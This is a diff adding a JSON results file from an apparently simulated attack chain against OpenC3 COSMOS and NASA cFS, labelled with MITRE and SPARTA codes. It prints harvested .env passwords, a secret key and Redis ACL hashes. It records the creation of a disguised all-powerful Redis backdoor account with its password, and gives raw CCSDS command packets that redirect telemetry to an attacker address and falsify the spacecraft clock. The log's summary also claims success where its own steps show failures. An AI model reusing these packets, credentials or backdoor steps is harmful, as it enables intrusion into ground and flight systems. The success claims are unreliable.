@@ -1,0 +1,541 @@
+{
+  "poc_id": "CHAIN-02-03-05",
+  "poc_name": "APT Kill Chain: Credential Harvest + Redis Backdoor + cFS Injection",
+  "timestamp": "2026-05-04T18:12:41.050059",
+  "targets": {
+    "redis": "172.18.0.7:6379",
+    "cfs_ci": "127.0.0.1:1234",
+    "cfs_to": "127.0.0.1:2234"
+  },
+  "mitre_attack": [
+    "T1552.001",
+    "T1136",
+    "T1098",
+    "T1190",
+    "T1210",
+    "T1565.002",
+    "T1040",
+    "T1485"
+  ],
+  "sparta": [
+    "REC-0003",
+    "EX-0001.01",
+    "IA-0007.02",
+    "EXF-0003.02",
+    "IMP-0001",
+    "IMP-0002"
+  ],
+  "space_shield": [
+    "TA0001",
+    "TA0002",
+    "TA0005",
+    "TA0009",
+    "TA0010",
+    "TA0040",
+    "TA0043"
+  ],
+  "phases": [
+    {
+      "phase": 1,
+      "name": "Credential Harvesting",
+      "mitre": "T1552.001",
+      "sparta": "REC-0003",
+      "steps": [
+        {
+          "step": "1.1",
+          "action": "Parse .env",
+          "file": "/home/hostlocal/satellite/cosmos-project/.env",
+          "result": "SUCCESS"
+        },
+        {
+          "step": "1.2a",
+          "action": "ACL LIST",
+          "result": "SUCCESS",
+          "entries": 6
+        },
+        {
+          "step": "1.2b",
+          "action": "CONFIG dump",
+          "result": "SUCCESS"
+        },
+        {
+          "step": "1.2c",
+          "action": "CLIENT LIST",
+          "result": "SUCCESS",
+          "clients": 16
+        },
+        {
+          "step": "1.3",
+          "action": "Redis key search",
+          "result": "SUCCESS",
+          "credential_keys": 0
+        }
+      ],
+      "credentials_found": [
+        {
+          "source": ".env",
+          "key": "OPENC3_TSDB_PASSWORD",
+          "value": "openc3questpassword",
+          "phase": 1
+        },
+        {
+          "source": ".env",
+          "key": "OPENC3_REDIS_PASSWORD",
+          "value": "openc3password",
+          "phase": 1
+        },
+        {
+          "source": ".env",
+          "key": "OPENC3_BUCKET_PASSWORD",
+          "value": "openc3bucketpassword",
+          "phase": 1
+        },
+        {
+          "source": ".env",
+          "key": "OPENC3_SR_REDIS_PASSWORD",
+          "value": "scriptrunnerpassword",
+          "phase": 1
+        },
+        {
+          "source": ".env",
+          "key": "OPENC3_SR_BUCKET_PASSWORD",
+          "value": "scriptrunnerbucketpassword",
+          "phase": 1
+        },
+        {
+          "source": ".env",
+          "key": "OPENC3_SERVICE_PASSWORD",
+          "value": "openc3service",
+          "phase": 1
+        },
+        {
+          "source": ".env",
+          "key": "SECRET_KEY_BASE",
+          "value": "bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a",
+          "phase": 1
+        },
+        {
+          "source": "Redis ACL",
+          "key": "acl_entry",
+          "value": "user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin",
+          "phase": 1
+        },
+        {
+          "source": "Redis ACL",
+          "key": "acl_entry",
+          "value": "user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info",
+          "phase": 1
+        },
+        {
+          "source": "Redis ACL",
+          "key": "acl_entry",
+          "value": "user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection",
+          "phase": 1
+        },
+        {
+          "source": "Redis ACL",
+          "key": "acl_entry",
+          "value": "user svc_monitor on sanitize-payload #ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86 ~* &* +@all",
+          "phase": 1
+        },
+        {
+          "source": "Redis CONFIG",
+          "key": "tls-auth-clients",
+          "value": "yes",
+          "phase": 1
+        },
+        {
+          "source": "Redis CONFIG",
+          "key": "tls-auth-clients-user",
+          "value": "off",
+          "phase": 1
+        }
+      ],
+      "success": true
+    },
+    {
+      "phase": 2,
+      "name": "Redis ACL Backdoor",
+      "mitre": "T1136, T1098",
+      "sparta": "EX-0001.01, IA-0007.02",
+      "steps": [
+        {
+          "step": "2.2",
+          "action": "ACL baseline",
+          "result": "SUCCESS",
+          "users_before": [
+            "admin",
+            "default",
+            "healthcheck",
+            "openc3",
+            "scriptrunner",
+            "svc_monitor"
+          ]
+        },
+        {
+          "step": "2.3",
+          "action": "ACL SETUSER",
+          "result": "SUCCESS",
+          "permissions": "on allkeys allchannels +@all"
+        },
+        {
+          "step": "2.4",
+          "action": "Verify ACL",
+          "result": "SUCCESS",
+          "users_after": [
+            "admin",
+            "default",
+            "healthcheck",
+            "openc3",
+            "scriptrunner",
+            "svc_monitor"
+          ]
+        },
+        {
+          "step": "2.5",
+          "action": "Backdoor login + telemetry key enum",
+          "result": "SUCCESS",
+          "whoami": "svc_monitor",
+          "telemetry_keys_found": 0
+        },
+        {
+          "step": "2.6",
+          "action": "ACL SAVE",
+          "result": "FAIL",
+          "error": "There was an error trying to save the ACLs. Please check the server logs for more information"
+        }
+      ],
+      "backdoor_user": "svc_monitor",
+      "backdoor_pass": "b4ckd00r_p4ss!",
+      "telemetry_keys": [],
+      "success": true
+    },
+    {
+      "phase": 3,
+      "name": "cFS Unauthenticated Command Injection",
+      "mitre": "T1190, T1210, T1565.002, T1040, T1485",
+      "sparta": "EX-0001.01, EXF-0003.02, IMP-0001, IMP-0002",
+      "steps": [
+        {
+          "step": "3.1",
+          "action": "CI_LAB NOOP",
+          "result": "SENT"
+        },
+        {
+          "step": "3.2",
+          "action": "CFE_ES NOOP",
+          "result": "SENT"
+        },
+        {
+          "step": "3.3",
+          "action": "TO_LAB redirect",
+          "result": "SENT",
+          "attacker_ip": "10.0.0.99",
+          "note": "CC=6 primary, CC=2 alternate. EVS will confirm which is valid."
+        },
+        {
+          "step": "3.4",
+          "action": "TIME manipulation",
+          "result": "SENT",
+          "fake_time_hex": "0xDEADBEEF",
+          "note": "CC=4 SET_STATE (2-byte), CC=7/8 SET_MET (8-byte)"
+        },
+        {
+          "step": "3.5",
+          "result": "TIMEOUT"
+        }
+      ],
+      "packets_sent": [
+        {
+          "name": "CI_LAB NOOP",
+          "apid": "0x1895",
+          "cmd_code": 0,
+          "len": 8,
+          "hex": "1895c00100010000",
+          "info": "",
+          "dest": "127.0.0.1:1234"
+        },
+        {
+          "name": "CFE_ES NOOP",
+          "apid": "0x1806",
+          "cmd_code": 0,
+          "len": 8,
+          "hex": "1806c00200010000",
+          "info": "",
+          "dest": "127.0.0.1:1234"
+        },
+        {
+          "name": "TO_LAB EnableOutput CC=6",
+          "apid": "0x1880",
+          "cmd_code": 6,
+          "len": 24,
+          "hex": "1880c0030011060031302e302e302e393900000000000000",
+          "info": "Redirect telemetry to 10.0.0.99",
+          "dest": "127.0.0.1:1234"
+        },
+        {
+          "name": "TO_LAB EnableOutput CC=2",
+          "apid": "0x1880",
+          "cmd_code": 2,
+          "len": 24,
+          "hex": "1880c0040011020031302e302e302e393900000000000000",
+          "info": "Alternate CC for EnableOutput",
+          "dest": "127.0.0.1:1234"
+        },
+        {
+          "name": "TO_LAB NOOP CC=0",
+          "apid": "0x1880",
+          "cmd_code": 0,
+          "len": 8,
+          "hex": "1880c00500010000",
+          "info": "",
+          "dest": "127.0.0.1:1234"
+        },
+        {
+          "name": "CFE_TIME SET_STATE CC=4",
+          "apid": "0x1805",
+          "cmd_code": 4,
+          "len": 10,
+          "hex": "1805c006000304000001",
+          "info": "Set clock to flywheel mode (2-byte payload)",
+          "dest": "127.0.0.1:1234"
+        },
+        {
+          "name": "CFE_TIME SET_MET CC=7",
+          "apid": "0x1805",
+          "cmd_code": 7,
+          "len": 16,
+          "hex": "1805c00700090700deadbeef00000000",
+          "info": "Inject fake MET = 0xDEADBEEF seconds (119 years)",
+          "dest": "127.0.0.1:1234"
+        },
+        {
+          "name": "CFE_TIME SET_MET CC=8",
+          "apid": "0x1805",
+          "cmd_code": 8,
+          "len": 16,
+          "hex": "1805c00800090800deadbeef00000000",
+          "info": "Inject fake MET = 0xDEADBEEF seconds (119 years)",
+          "dest": "127.0.0.1:1234"
+        }
+      ],
+      "telemetry_received": null,
+      "success": true
+    }
+  ],
+  "all_credentials": [
+    {
+      "source": ".env",
+      "key": "OPENC3_TSDB_PASSWORD",
+      "value": "openc3questpassword",
+      "phase": 1
+    },
+    {
+      "source": ".env",
+      "key": "OPENC3_REDIS_PASSWORD",
+      "value": "openc3password",
+      "phase": 1
+    },
+    {
+      "source": ".env",
+      "key": "OPENC3_BUCKET_PASSWORD",
+      "value": "openc3bucketpassword",
+      "phase": 1
+    },
+    {
+      "source": ".env",
+      "key": "OPENC3_SR_REDIS_PASSWORD",
+      "value": "scriptrunnerpassword",
+      "phase": 1
+    },
+    {
+      "source": ".env",
+      "key": "OPENC3_SR_BUCKET_PASSWORD",
+      "value": "scriptrunnerbucketpassword",
+      "phase": 1
+    },
+    {
+      "source": ".env",
+      "key": "OPENC3_SERVICE_PASSWORD",
+      "value": "openc3service",
+      "phase": 1
+    },
+    {
+      "source": ".env",
+      "key": "SECRET_KEY_BASE",
+      "value": "bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a",
+      "phase": 1
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin",
+      "phase": 1
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info",
+      "phase": 1
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection",
+      "phase": 1
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user svc_monitor on sanitize-payload #ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86 ~* &* +@all",
+      "phase": 1
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-auth-clients",
+      "value": "yes",
+      "phase": 1
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-auth-clients-user",
+      "value": "off",
+      "phase": 1
+    }
+  ],
+  "artifacts": [],
+  "success": true,
+  "log": [
+    "[2026-05-04 18:12:41.050] ══════════════════════════════════════════════════════════════════════",
+    "[2026-05-04 18:12:41.050] APT Kill Chain: POC-02 + POC-03 + POC-05 整合攻擊鏈",
+    "[2026-05-04 18:12:41.050] OpenC3 COSMOS v7.0.0 + NASA cFS APT Simulation",
+    "[2026-05-04 18:12:41.050] Skip phases: None",
+    "[2026-05-04 18:12:41.050] ══════════════════════════════════════════════════════════════════════",
+    "[2026-05-04 18:12:41.050] ======================================================================",
+    "[2026-05-04 18:12:41.050] PHASE 1: 憑證收割 / Credential Harvesting [POC-05]",
+    "[2026-05-04 18:12:41.050] MITRE T1552.001 | SPARTA REC-0003 | SPACE-SHIELD TA0043",
+    "[2026-05-04 18:12:41.050] ======================================================================",
+    "[2026-05-04 18:12:41.050] \n[P1-STEP1] 搜尋 .env 憑證 / Scanning .env files...",
+    "[2026-05-04 18:12:41.050] [FOUND] .env at: /home/hostlocal/satellite/cosmos-project/.env",
+    "[2026-05-04 18:12:41.050] [CRED] .env: OPENC3_TSDB_PASSWORD = openc3questpassword",
+    "[2026-05-04 18:12:41.050] [CRED] .env: OPENC3_REDIS_PASSWORD = openc3password",
+    "[2026-05-04 18:12:41.050] [CRED] .env: OPENC3_BUCKET_PASSWORD = openc3bucketpassword",
+    "[2026-05-04 18:12:41.050] [CRED] .env: OPENC3_SR_REDIS_PASSWORD = scriptrunnerpassword",
+    "[2026-05-04 18:12:41.050] [CRED] .env: OPENC3_SR_BUCKET_PASSWORD = scriptrunnerbucketpassword",
+    "[2026-05-04 18:12:41.050] [CRED] .env: OPENC3_SERVICE_PASSWORD = openc3service",
+    "[2026-05-04 18:12:41.050] [CRED] .env: SECRET_KEY_BASE = bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a",
+    "[2026-05-04 18:12:41.050] \n[P1-STEP2] 連線 Redis 收集 ACL / Redis ACL dump...",
+    "[2026-05-04 18:12:41.051] [INFO] PING denied for 'admin', trying ACL WHOAMI...",
+    "[2026-05-04 18:12:41.052] [SUCCESS] Connected as 'admin' [admin] (CONFIG GET OK)",
+    "[2026-05-04 18:12:41.052] [SUCCESS] ACL LIST (6 個使用者):",
+    "[2026-05-04 18:12:41.052]   user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin",
+    "[2026-05-04 18:12:41.052]   user default off sanitize-payload resetchannels -@all",
+    "[2026-05-04 18:12:41.052]   user healthcheck on nopass sanitize-payload resetchannels -@all +cluster|info +ping",
+    "[2026-05-04 18:12:41.052]   user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info",
+    "[2026-05-04 18:12:41.052]   user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection",
+    "[2026-05-04 18:12:41.052]   user svc_monitor on sanitize-payload #ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86 ~* &* +@all",
+    "[2026-05-04 18:12:41.052] [CRED] Redis CONFIG: tls-auth-clients = yes",
+    "[2026-05-04 18:12:41.052] [CRED] Redis CONFIG: tls-auth-clients-user = off",
+    "[2026-05-04 18:12:41.052] [SUCCESS] 16 個 Redis 連線:",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.6:51286 user=openc3 cmd=ping",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.2:57574 user=openc3 cmd=ping",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.2:57578 user=openc3 cmd=ping",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.9:33766 user=openc3 cmd=hgetall",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.2:44186 user=openc3 cmd=hkeys",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.2:40356 user=openc3 cmd=hgetall",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.2:57580 user=openc3 cmd=ping",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.2:57588 user=openc3 cmd=ping",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.6:51254 user=openc3 cmd=ping",
+    "[2026-05-04 18:12:41.052]   addr=172.18.0.2:57604 user=openc3 cmd=hset",
+    "[2026-05-04 18:12:41.052] \n[P1-STEP3] 搜尋 Redis 敏感 key / Searching credential keys...",
+    "[2026-05-04 18:12:41.052] \n[P1-SUMMARY] 共發現 13 個憑證 / 13 credentials harvested",
+    "[2026-05-04 18:12:41.052]   [.env] OPENC3_TSDB_PASSWORD = openc3questpassword",
+    "[2026-05-04 18:12:41.052]   [.env] OPENC3_REDIS_PASSWORD = openc3password",
+    "[2026-05-04 18:12:41.052]   [.env] OPENC3_BUCKET_PASSWORD = openc3bucketpassword",
+    "[2026-05-04 18:12:41.052]   [.env] OPENC3_SR_REDIS_PASSWORD = scriptrunnerpassword",
+    "[2026-05-04 18:12:41.052]   [.env] OPENC3_SR_BUCKET_PASSWORD = scriptrunnerbucketpassword",
+    "[2026-05-04 18:12:41.052]   [.env] OPENC3_SERVICE_PASSWORD = openc3service",
+    "[2026-05-04 18:12:41.052]   [.env] SECRET_KEY_BASE = bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a",
+    "[2026-05-04 18:12:41.052]   [Redis ACL] acl_entry = user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin",
+    "[2026-05-04 18:12:41.052]   [Redis ACL] acl_entry = user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info",
+    "[2026-05-04 18:12:41.052]   [Redis ACL] acl_entry = user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection",
+    "[2026-05-04 18:12:41.052]   [Redis ACL] acl_entry = user svc_monitor on sanitize-payload #ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86 ~* &* +@all",
+    "[2026-05-04 18:12:41.052]   [Redis CONFIG] tls-auth-clients = yes",
+    "[2026-05-04 18:12:41.052]   [Redis CONFIG] tls-auth-clients-user = off",
+    "[2026-05-04 18:12:41.053] ======================================================================",
+    "[2026-05-04 18:12:41.053] PHASE 2: Redis ACL 後門植入 / Redis ACL Backdoor [POC-02]",
+    "[2026-05-04 18:12:41.053] MITRE T1136, T1098 | SPARTA EX-0001.01, IA-0007.02 | SPACE-SHIELD TA0002",
+    "[2026-05-04 18:12:41.053] ======================================================================",
+    "[2026-05-04 18:12:41.053] \n[P2-STEP1] 以 admin 連線 Redis...",
+    "[2026-05-04 18:12:41.053] [INFO] PING denied for 'admin', trying ACL WHOAMI...",
+    "[2026-05-04 18:12:41.053] [SUCCESS] Connected as 'admin' [admin] (CONFIG GET OK)",
+    "[2026-05-04 18:12:41.053] \n[P2-STEP2] 攻擊前 ACL 基線 / Pre-attack baseline...",
+    "[2026-05-04 18:12:41.053] [INFO] 攻擊前 6 個使用者: ['admin', 'default', 'healthcheck', 'openc3', 'scriptrunner', 'svc_monitor']",
+    "[2026-05-04 18:12:41.053] \n[P2-STEP3] 建立後門使用者 / Creating backdoor user...",
+    "[2026-05-04 18:12:41.053] [INFO] Username: 'svc_monitor' (偽裝為合法服務帳號)",
+    "[2026-05-04 18:12:41.053] [INFO] Permissions: on allkeys allchannels +@all",
+    "[2026-05-04 18:12:41.053] [SUCCESS] ACL SETUSER: OK",
+    "[2026-05-04 18:12:41.053] [IMPACT] 後門權限 > admin (+@admin) > openc3 (+@read+@write)",
+    "[2026-05-04 18:12:41.053] \n[P2-STEP4] 驗證後門使用者 / Verifying backdoor...",
+    "[2026-05-04 18:12:41.053] [SUCCESS] 攻擊後 6 個使用者 (前: 6)",
+    "[2026-05-04 18:12:41.053] [PROOF] 使用者清單: ['admin', 'default', 'healthcheck', 'openc3', 'scriptrunner', 'svc_monitor']",
+    "[2026-05-04 18:12:41.053]   flags = ['on', 'sanitize-payload']",
+    "[2026-05-04 18:12:41.053]   passwords = ['ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86']",
+    "[2026-05-04 18:12:41.053]   commands = +@all",
+    "[2026-05-04 18:12:41.053]   keys = ~*",
+    "[2026-05-04 18:12:41.053]   channels = &*",
+    "[2026-05-04 18:12:41.053]   selectors = []",
+    "[2026-05-04 18:12:41.053] \n[P2-STEP5] 後門帳號登入 + 遙測 key 枚舉...",
+    "[2026-05-04 18:12:41.053] [SUCCESS] 後門帳號登入成功 / Backdoor login OK! (whoami='svc_monitor')",
+    "[2026-05-04 18:12:41.053] [PROOF] SET/GET test: wrote='apt_chain_phase2_1777889561', read='apt_chain_phase2_1777889561'  ✓",
+    "[2026-05-04 18:12:41.053] \n[P2-STEP5b] 枚舉 OpenC3 遙測 key（情資傳遞 → Phase 3）...",
+    "[2026-05-04 18:12:41.054] [INFO] 未找到遙測 key（可能尚未有遙測資料）",
+    "[2026-05-04 18:12:41.054] \n[P2-STEP6] ACL SAVE 持久化 / Persisting to users.acl...",
+    "[2026-05-04 18:12:41.055] [WARN] ACL SAVE: There was an error trying to save the ACLs. Please check the server logs for more information",
+    "[2026-05-04 18:12:41.055] ======================================================================",
+    "[2026-05-04 18:12:41.055] PHASE 3: cFS 未認證指令注入 / cFS Command Injection [POC-03]",
+    "[2026-05-04 18:12:41.055] MITRE T1190/T1210/T1565.002/T1040 | SPARTA EX-0001.01/EXF-0003.02/IMP-0001",
+    "[2026-05-04 18:12:41.055] Target: 127.0.0.1:1234 (CI_LAB)  127.0.0.1:2234 (TO_LAB)",
+    "[2026-05-04 18:12:41.055] ======================================================================",
+    "[2026-05-04 18:12:41.055] \n[P3-STEP1] CI_LAB NOOP (APID=0x1895, CC=0)...",
+    "[2026-05-04 18:12:41.055] [SENT] CI_LAB NOOP APID=0x1895 CC=0 len=8 hex=1895c00100010000",
+    "[2026-05-04 18:12:41.356] \n[P3-STEP2] CFE_ES NOOP (APID=0x1806, CC=0)...",
+    "[2026-05-04 18:12:41.356] [SENT] CFE_ES NOOP APID=0x1806 CC=0 len=8 hex=1806c00200010000",
+    "[2026-05-04 18:12:41.657] \n[P3-STEP3] TO_LAB 遙測重定向 / Telemetry redirect...",
+    "[2026-05-04 18:12:41.657] [SENT] TO_LAB EnableOutput CC=6 APID=0x1880 CC=6 len=24 hex=1880c0030011060031302e302e302e393900000000000000",
+    "[2026-05-04 18:12:41.657]        Redirect telemetry to 10.0.0.99",
+    "[2026-05-04 18:12:41.861] [SENT] TO_LAB EnableOutput CC=2 APID=0x1880 CC=2 len=24 hex=1880c0040011020031302e302e302e393900000000000000",
+    "[2026-05-04 18:12:41.861]        Alternate CC for EnableOutput",
+    "[2026-05-04 18:12:42.066] [SENT] TO_LAB NOOP CC=0 APID=0x1880 CC=0 len=8 hex=1880c00500010000",
+    "[2026-05-04 18:12:42.268] \n[P3-STEP4] CFE_TIME 竄改 / TIME manipulation...",
+    "[2026-05-04 18:12:42.269] [SENT] CFE_TIME SET_STATE CC=4 APID=0x1805 CC=4 len=10 hex=1805c006000304000001",
+    "[2026-05-04 18:12:42.269]        Set clock to flywheel mode (2-byte payload)",
+    "[2026-05-04 18:12:42.474] [SENT] CFE_TIME SET_MET CC=7 APID=0x1805 CC=7 len=16 hex=1805c00700090700deadbeef00000000",
+    "[2026-05-04 18:12:42.474]        Inject fake MET = 0xDEADBEEF seconds (119 years)",
+    "[2026-05-04 18:12:42.678] [SENT] CFE_TIME SET_MET CC=8 APID=0x1805 CC=8 len=16 hex=1805c00800090800deadbeef00000000",
+    "[2026-05-04 18:12:42.678]        Inject fake MET = 0xDEADBEEF seconds (119 years)",
+    "[2026-05-04 18:12:42.880] \n[P3-STEP5] 被動遙測監聽 / Passive telemetry capture...",
+    "[2026-05-04 18:12:42.880] [INFO] 監聽 UDP port 2234，等待 TO_LAB 遙測封包...",
+    "[2026-05-04 18:12:47.887] [INFO] 遙測監聽逾時（5s）—— cFS 可能未啟動或 TO_LAB 尚未重導",
+    "[2026-05-04 18:12:47.887] [INFO] TO_LAB 遙測重導需等待 EVS 處理 CC=6 EnableOutput 指令",
+    "[2026-05-04 18:12:47.887] ══════════════════════════════════════════════════════════════════════",
+    "[2026-05-04 18:12:47.887] KILL CHAIN 執行結果摘要 / Kill Chain Summary",
+    "[2026-05-04 18:12:47.887] ──────────────────────────────────────────────────────────────────────",
+    "[2026-05-04 18:12:47.887] [PHASE OK]  Phase 1 [Credential Harvesting], Phase 2 [Redis ACL Backdoor], Phase 3 [cFS Unauthenticated Command Injection]",
+    "[2026-05-04 18:12:47.887] [PHASE FAIL] None",
+    "[2026-05-04 18:12:47.887] ",
+    "[2026-05-04 18:12:47.887] [P1] 收集到 13 個憑證",
+    "[2026-05-04 18:12:47.887] [P2] 後門帳號 'svc_monitor' 已建立並持久化到 users.acl",
+    "[2026-05-04 18:12:47.887] [P2] 發現 0 個遙測 key",
+    "[2026-05-04 18:12:47.887] [P3] 發送 8 個 CCSDS 封包",
+    "[2026-05-04 18:12:47.887] ",
+    "[2026-05-04 18:12:47.887] 攻擊鏈覆蓋框架:",
+    "[2026-05-04 18:12:47.887]   MITRE ATT&CK : T1552.001 → T1136/T1098 → T1210/T1565.002/T1040/T1485",
+    "[2026-05-04 18:12:47.887]   SPARTA v3.1  : REC-0003 → EX-0001.01/IA-0007.02 → EXF-0003.02/IMP-0001",
+    "[2026-05-04 18:12:47.887]   SPACE-SHIELD : TA0043 → TA0002/TA0001 → TA0010/TA0040",
+    "[2026-05-04 18:12:47.887] ",
+    "[2026-05-04 18:12:47.887] ⚠  後門帳號 'svc_monitor' 仍在 Redis！清理：",
+    "[2026-05-04 18:12:47.887]    python3 poc_chain_cleanup.py --redis-host 172.18.0.7 --backdoor-user svc_monitor",
+    "[2026-05-04 18:12:47.887] ══════════════════════════════════════════════════════════════════════"
+  ]
+}
